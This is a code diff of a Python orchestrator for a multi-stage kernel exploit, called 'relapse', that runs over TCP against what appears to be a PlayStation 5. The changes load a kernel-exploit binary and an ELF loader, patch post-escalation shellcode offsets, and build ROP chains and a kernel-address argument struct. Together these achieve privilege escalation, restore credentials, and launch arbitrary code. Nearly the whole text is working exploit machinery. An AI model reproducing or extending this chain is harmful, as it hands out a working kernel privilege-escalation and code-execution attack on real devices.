@@ -73,6 +73,29 @@ def _u64(data, off=0):
     return struct.unpack_from('<Q', data, off)[0]
 
 
+_POST_ESC_MCPY_DISPS = (
+    (0x33B88, 0x00),   # zero_globals[0]
+    (0x33B90, 0x08),   # zero_globals loop start
+    (0x33BE0, 0x58),   # zero_globals loop end (exclusive)
+    (0x33BB8, 0x30),   # dhcp6_fd    = session_head + 0x30
+    (0x33BBC, 0x34),   # ra_fd       = session_head + 0x34
+    (0x33BC0, 0x38),   # epoll_fd    = session_head + 0x38
+)
+
+
+def _patch_post_esc(bin_data, sn):
+    """Translate post_esc.bin's baked-in 13.20 mcpy-relative offsets."""
+    data = bytearray(bin_data)
+    base = sn['session_head'] - sn['plt_memcpy']
+    for old, delta in _POST_ESC_MCPY_DISPS:
+        pat = struct.pack('<I', old)
+        pos = data.find(pat)
+        if pos < 0 or data.find(pat, pos + 1) != -1:
+            raise RuntimeError(
+                f'post_esc.bin: expected exactly one 0x{old:x} displacement')
+        struct.pack_into('<I', data, pos, (base + delta) & 0xFFFFFFFF)
+    return bytes(data)
+
 
 class RelapseOrchestrator(RelapseStageMixin):
     """Drives the multi-stage relapse exploit over TCP."""
@@ -303,16 +326,18 @@ class RelapseOrchestrator(RelapseStageMixin):
 
         # ── Load payload files ──
         base_dir = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
-        payload_path = os.path.join(base_dir, 'external/elfldr-ps5.elf')
+        kexp_path = os.path.join(base_dir, 'external/wobkot-kexp.bin')
+        payload_path = os.path.join(base_dir, 'external/wobkot-elfldr.elf')
+        kexp_bin = open(kexp_path, 'rb').read()
         elfldr_bin = open(payload_path, 'rb').read()
-        post_esc_bin = open(os.path.join(base_dir, 'external/post_esc_nkexp.bin'), 'rb').read()
+        post_esc_raw = open(os.path.join(base_dir, 'external/post_esc.bin'), 'rb').read()
+        post_esc_bin = _patch_post_esc(post_esc_raw, self.fw.sn)
         repair_bin = open(os.path.join(base_dir,
                                        'external/post_return_repair.bin'), 'rb').read()
         if hashlib.sha256(repair_bin).hexdigest() != POST_RETURN_REPAIR_SHA256:
             raise RuntimeError('post-return repair shellcode checksum changed')
-        sc_min_pages = max(0x4000, (len(post_esc_bin) + POST_RETURN_REPAIR_OFFSET + 0xFFF) & ~0xFFF)
         if len(post_esc_bin) >= POST_RETURN_REPAIR_OFFSET or \
-                POST_RETURN_REPAIR_OFFSET + len(repair_bin) > sc_min_pages:
+                POST_RETURN_REPAIR_OFFSET + len(repair_bin) > 0x4000:
             raise RuntimeError('repair shellcode overlaps post_esc or JIT mapping')
 
         # ── Park AIO workers ──
@@ -636,19 +661,19 @@ class RelapseOrchestrator(RelapseStageMixin):
         print(f'[+] Privilege escalation complete!')
         _phase('priv_esc')
 
-        # ── Post-escalation mega shellcode: cleanup + direct elfldr load ──
-        # Pre-loads elfldr into staging memory, then one shellcode call does
-        # pipes, crossing, fhold, waiter cleanup, ELF loading (JIT+reloc),
-        # IPv6 socket R/W setup, elfldr launch, OID restore, ucred restore.
+        # ── Post-escalation mega shellcode: cleanup + kexp load + launch ──
+        # Pre-loads kexp+elfldr into staging memory, then one shellcode call
+        # does pipes, crossing, fhold, waiter cleanup, OID restore, AIO cancel,
+        # jitshm+mmap+memcpy for kexp, mmap+memcpy for elfldr, pthread_create+join.
         PAGE_SIZE = 0x4000
         allproc_addr = self.kbase + self.ko['allproc']
         LK_OFFSETS = self.fw.lk
 
         print(f'\n[*] Loading shellcode + binaries...')
-        post_esc_entry_off = 0x1B0
+        post_esc_entry_off = 0x1C0
 
         # JIT + mmap for shellcode
-        sc_pages = max(PAGE_SIZE, (len(post_esc_bin) + POST_RETURN_REPAIR_OFFSET + 0xFFF) & ~0xFFF)
+        sc_pages = PAGE_SIZE
         chain = self.stage_jitshm_create(sc_pages)
         self._send_chain(chain)
         sc_fd = struct.unpack_from('<q', _recv_exact(conn, 8), 0)[0]
@@ -670,19 +695,22 @@ class RelapseOrchestrator(RelapseStageMixin):
         conn.sendall(post_esc_bin.ljust((len(post_esc_bin) + 0xF) & ~0xF, b'\x00'))
         _recv_exact(conn, 4)
 
-        # Pre-load elfldr.elf into RW staging mmap (shellcode parses it)
-        staging_pages = (len(elfldr_bin) + PAGE_SIZE - 1) & ~(PAGE_SIZE - 1)
-        chain = self.stage_mmap_fd(staging_pages, 0xFFFFFFFF, prot=3, flags=0x1002)
+        # Pre-load kexp+elfldr into single RW staging mmap
+        kexp_pages = (len(kexp_bin) + PAGE_SIZE - 1) & ~(PAGE_SIZE - 1)
+        elfldr_pages = (len(elfldr_bin) + PAGE_SIZE - 1) & ~(PAGE_SIZE - 1)
+        staging_total = kexp_pages + elfldr_pages
+        chain = self.stage_mmap_fd(staging_total, 0xFFFFFFFF, prot=3, flags=0x1002)
         self._send_chain(chain)
-        elfldr_staging = _u64(_recv_exact(conn, 8))
+        kexp_staging = _u64(_recv_exact(conn, 8))
+        elfldr_staging = kexp_staging + kexp_pages
 
-        chain = self.stage_recv_into(elfldr_staging, staging_pages)
+        chain = self.stage_recv_into(kexp_staging, staging_total)
         self._send_chain(chain)
         time.sleep(0.005)
-        conn.sendall(elfldr_bin.ljust(staging_pages, b'\x00'))
+        staging_blob = kexp_bin.ljust(kexp_pages, b'\x00') + elfldr_bin.ljust(elfldr_pages, b'\x00')
+        conn.sendall(staging_blob)
         _recv_exact(conn, 4)
-
-        print(f'  sc=0x{sc_base:x} staging=0x{elfldr_staging:x}')
+        print(f'  sc=0x{sc_base:x} staging=0x{kexp_staging:x} (kexp+elfldr {staging_total:#x}B)')
         _phase('load_binaries')
 
         # Resolve numeric MIBs from OID structs
@@ -711,7 +739,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         S = self.SCRATCH
         ARGS_ADDR = S + 0x0300
 
-        # Pack mega3 args struct
+        # Pack mega2 args struct
         args = bytearray()
         args += struct.pack('<Q', self.LK + LK_OFFSETS['sysctl'])       # +0x00
         args += struct.pack('<Q', self.LK + LK_OFFSETS['pipe2'])        # +0x08
@@ -724,7 +752,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         args += struct.pack('<IIII', 3, 3, mib_oidc_len, 0)            # +0x50
         args += struct.pack('<QQ', fd_ptr, found_proc)                  # +0x60
         args += struct.pack('<II', ro['proc_aio_info'], ro['aio_group']['waiters'])  # +0x70
-        args += struct.pack('<II', ro['oid_original_kind'], 0)            # +0x78: okind, pad
+        args += struct.pack('<II', ro['oid_original_kind'], 0)            # +0x78
         args += struct.pack('<QQ', oid_c_kind_addr, oid_c_arg1_addr)    # +0x80
         args += struct.pack('<II', saved_oid_c_arg1[0], saved_oid_c_arg1[1])  # +0x90
         args += struct.pack('<QQ', oid_b_kind, oid_b_arg1)              # +0x98
@@ -732,30 +760,31 @@ class RelapseOrchestrator(RelapseStageMixin):
         args += struct.pack('<QQ', oid_a_kind, oid_a_arg1)              # +0xB0
         args += struct.pack('<II', saved_oid_a_arg1[0], saved_oid_a_arg1[1])  # +0xC0
         args += struct.pack('<II', len(cleanup_ids), len(valid_aio_fds))  # +0xC8
-        # +0xD0: fn_memcpy
-        args += struct.pack('<Q', self.N + self.fw.sn['plt_memcpy'])
-        # +0xD8: elfldr_staging (raw ELF bytes in RW mmap)
-        args += struct.pack('<Q', elfldr_staging)
-        # +0xE0: elfldr_size (u32) + pad (u32)
-        args += struct.pack('<II', len(elfldr_bin), 0)
-        # +0xE8: fn_jitshm_create, +0xF0: fn_mmap
+        # +0xD0: fn_jitshm_create
         args += struct.pack('<Q', self.LK + LK_OFFSETS['jitshm_create'])
+        # +0xD8: fn_mmap
         args += struct.pack('<Q', self.LK + LK_OFFSETS['mmap'])
-        # +0xF8: kernel_data_base
-        kernel_data_base = self.kbase + self.ko['kdata_delta']
-        args += struct.pack('<Q', kernel_data_base)
-        # +0x100: fn_dlsym (sceKernelDlsym in libkernel)
-        args += struct.pack('<Q', self.LK + LK_OFFSETS['kernel_dlsym'])
-        # +0x108: ucred address for restore
+        # +0xE0: fn_pthread_create
+        args += struct.pack('<Q', self.N + self.fw.sn['plt_pthread_create'])
+        # +0xE8: fn_pthread_join
+        args += struct.pack('<Q', self.N + self.fw.sn['plt_pthread_join'])
+        # +0xF0: fn_memcpy
+        args += struct.pack('<Q', self.N + self.fw.sn['plt_memcpy'])
+        # +0xF8: allproc_addr
+        args += struct.pack('<Q', allproc_addr)
+        # +0x100: kexp_staging
+        args += struct.pack('<Q', kexp_staging)
+        # +0x108: kexp_size, elfldr_size
+        args += struct.pack('<II', len(kexp_bin), len(elfldr_bin))
+        # +0x110: elfldr_staging
+        args += struct.pack('<Q', elfldr_staging)
+        # +0x118: ucred address for restore
         args += struct.pack('<Q', ucred)
-        # +0x110: original ucred values (13 × u32 + 1 pad = 56B → +0x148)
+        # +0x120: original ucred values (13 × u32 + 3 pad = 64B → +0x160)
         for v in orig_ucred:
             args += struct.pack('<I', v)
-        args += struct.pack('<I', 0)  # pad to +0x148
-        # +0x148: fn_lk_socket, +0x150: fn_lk_setsockopt
-        args += struct.pack('<Q', self.LK + LK_OFFSETS['socket'])
-        args += struct.pack('<Q', self.LK + LK_OFFSETS['setsockopt'])
-        # +0x158: cleanup_ids[]
+        args += struct.pack('<III', 0, 0, 0)  # pad to +0x160
+        # +0x160: cleanup_ids[]
         for cid in cleanup_ids:
             args += struct.pack('<I', cid)
         for fd in valid_aio_fds:
@@ -773,10 +802,9 @@ class RelapseOrchestrator(RelapseStageMixin):
         self._send_chain(chain)
         sc_stack_top = _u64(_recv_exact(conn, 8)) + SC_STACK
 
-        result_abs_off = 0x158 + len(cleanup_ids) * 4 + len(valid_aio_fds) * 4
+        result_abs_off = 0x160 + len(cleanup_ids) * 4 + len(valid_aio_fds) * 4
         _phase('send_args')
-        print(f'[*] Running mega shellcode (cleanup + elfldr load + launch)...')
-        time.sleep(0.05)
+        print(f'[*] Running mega shellcode (cleanup + kexp + elfldr + launch)...')
         chain = self.stage_call_shellcode(
             sc_base + post_esc_entry_off, ARGS_ADDR,
             result_offset=result_abs_off, result_size=0x38,
@@ -793,20 +821,20 @@ class RelapseOrchestrator(RelapseStageMixin):
         sc_zeroed = struct.unpack_from('<i', result_data, 0x20)[0]
         sc_aio_rv = struct.unpack_from('<i', result_data, 0x24)[0]
         sc_closed = struct.unpack_from('<i', result_data, 0x28)[0]
-        sc_elfldr_rv = struct.unpack_from('<i', result_data, 0x2C)[0]
+        sc_kexp_rv = struct.unpack_from('<i', result_data, 0x2C)[0]
         sc_status = struct.unpack_from('<i', result_data, 0x30)[0]
 
         print(f'  pipes: master=[{master_rd},{master_wr}] victim=[{victim_rd},{victim_wr}]')
         print(f'  crossing: m_fdata=0x{sc_mfd:x} v_fdata=0x{sc_vfd:x}')
         print(f'  waiters zeroed: {sc_zeroed}/{len(cleanup_ids)}')
         print(f'  AIO cancel rv={sc_aio_rv}, fds closed={sc_closed}')
-        print(f'  elfldr rv={sc_elfldr_rv}, status={sc_status}')
+        print(f'  kexp rv={sc_kexp_rv}, status={sc_status}')
         _phase('mega_shellcode')
         if sc_status != 0:
             self._send_chain(self.stage_done(f'MEGA SHELLCODE FAIL status={sc_status}', halt=True))
             return False
 
-        # mega3 has returned with its sysctl OIDs restored. Its crossed pipe
+        # mega2 has returned with its sysctl OIDs restored. Its crossed pipe
         # pair remains open, so restore the ShellCore bounds before finishing.
         # Keep post_esc.bin unchanged.
         repair_code_len = (len(repair_bin) + 0xF) & ~0xF
